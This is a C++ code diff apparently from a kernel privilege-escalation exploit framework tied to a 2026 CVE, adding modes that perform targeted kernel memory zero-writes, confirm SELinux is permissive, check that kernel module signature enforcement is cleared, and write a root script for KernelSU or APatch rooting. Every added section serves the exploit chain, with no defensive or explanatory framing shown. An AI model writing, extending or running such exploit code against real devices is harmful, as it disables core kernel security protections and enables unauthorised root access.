@@ -379,6 +379,35 @@ namespace lsprivilege::session::backend {
             }
         }
 
+        /* One extra zero/value write used by W1c / --zero-only. */
+        template <class M>
+        Status zero_write_once(ExploitSession &session, uint64_t image_addr, bool leaf,
+                               const char *desc, const char *tag) {
+            const uintptr_t target =
+                    session.addresses.data_alias(static_cast<uintptr_t>(image_addr));
+            pr_info("%s: target image=0x%016llx alias=0x%016zx leaf=%d\n", tag,
+                    static_cast<unsigned long long>(image_addr), target, leaf ? 1 : 0);
+            if (!attack::in_direct_map(target)) {
+                pr_warning("%s: target is outside the kernel address bound, not attempting\n", tag);
+                return 0;
+            }
+            const memory::WriteRequest request = memory::WriteRequest::make(
+                target, memory::WriteMode::Zero, leaf);
+            const Status ok =
+                    Cve2026_43499Policy::template attack_write<M>(session, request, desc);
+            if (!ok) pr_warning("W1c: extra zero write did not verify\n");
+            return ok;
+        }
+
+        bool sig_enforce_is_clear(bool *readable) {
+            char buf[32] = {};
+            support::read_first_line("/sys/module/module/parameters/sig_enforce",
+                                     buf, sizeof(buf));
+            if (readable) *readable = std::strcmp(buf, "unreadable") != 0;
+            pr_info("sig_enforce=%s\n", buf);
+            return buf[0] == 'N' || buf[0] == '0';
+        }
+
         /* Stage: W1 SELinux plus the middleware-specific scratch / resident repair. */
         template <class M>
         StageResult w1(ExploitSession &session) {
@@ -409,6 +438,11 @@ namespace lsprivilege::session::backend {
                     return StageResult::Failed;
                 }
                 support::run_state::complete("w1a");
+                if (config::runtime_config_snapshot().run_mode == config::RunMode::W1Only) {
+                    pr_success("W1 done (w1-only); exiting before W1b/W2\n");
+                    support::log_sync();
+                    return StageResult::Done;
+                }
                 support::run_state::enter("w1b");
                 if (!w1_scratch_repair<M>(session)) return StageResult::Failed;
                 support::run_state::complete("w1b");
@@ -417,6 +451,11 @@ namespace lsprivilege::session::backend {
                 pr_success("SELinux already permissive\n");
                 support::run_state::complete("w1a");
                 support::run_state::complete("w1b");
+                if (config::runtime_config_snapshot().run_mode == config::RunMode::W1Only) {
+                    pr_success("W1 already done (w1-only); exiting\n");
+                    support::log_sync();
+                    return StageResult::Done;
+                }
             }
             return StageResult::Continue;
         }
@@ -452,9 +491,14 @@ namespace lsprivilege::session::backend {
                 config::runtime_config_snapshot().is_apatch() ? "APatch" : "KernelSU");
             return StageResult::Done;
         }
-        attack::write_root_script();
+        if (config::runtime_config_snapshot().run_mode == config::RunMode::Full) {
+            attack::write_root_script();
+        }
 
-        attack::apply_iomem_cache();
+        /* Image-alias targets are not bounded by the linear-map geometry from
+         * /proc/iomem; keep the expanded built-in bound instead of narrowing
+         * it with a possibly stale on-disk dump. */
+        pr_info("iomem cache: skipped (image-alias build)\n");
         support::log_startup_context();
         support::init_p0_profile();
         kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
@@ -513,6 +557,26 @@ namespace lsprivilege::session::backend {
             case StageResult::Continue:
                 break;
         }
+        const config::RuntimeConfig &runtime = config::runtime_config_snapshot();
+        if (runtime.run_mode == config::RunMode::ZeroOnly) {
+            if (!attack::check_selinux_off()) {
+                pr_warning("SELinux not Permissive; refusing zero-only write\n");
+                return StageResult::Failed;
+            }
+            if (!zero_write_once<M>(session, runtime.zero_write.image_addr,
+                                    runtime.zero_write.leaf, "W1c: extra zero write", "W1c")) {
+                return StageResult::Failed;
+            }
+            bool readable = false;
+            const bool cleared = sig_enforce_is_clear(&readable);
+            if (readable && !cleared) {
+                pr_warning("sig_enforce still enforcing after zero-only write\n");
+                return StageResult::Failed;
+            }
+            pr_success("zero-only done; exiting before W2\n");
+            support::log_sync();
+            return StageResult::Done;
+        }
         switch (w1<M>(session)) {
             case StageResult::Failed:
                 return StageResult::Failed;
@@ -520,6 +584,23 @@ namespace lsprivilege::session::backend {
                 return StageResult::Done;
             case StageResult::Continue:
                 break;
+        }
+        /* Legacy W1c env entry (kept for compatibility with existing callers). */
+        if (runtime.run_mode == config::RunMode::Full) {
+            const char *zero_env = getenv("GLK_ZERO_ADDR");
+            if (zero_env && zero_env[0]) {
+                errno = 0;
+                char *end = nullptr;
+                const unsigned long long addr = strtoull(zero_env, &end, 16);
+                if (addr == 0 || (end && *end != '\0')) {
+                    pr_warning("GLK_ZERO_ADDR is not a hex address, skipping\n");
+                } else {
+                    const char *leaf_env = getenv("GLK_ZERO_LEAF");
+                    const bool leaf = !(leaf_env && leaf_env[0] == '0');
+                    (void) zero_write_once<M>(session, static_cast<uint64_t>(addr),
+                                              leaf, "W1c: extra zero write", "W1c");
+                }
+            }
         }
 
         /* W2+W3 as a retryable chain: a missed W3 write or probe can kill the
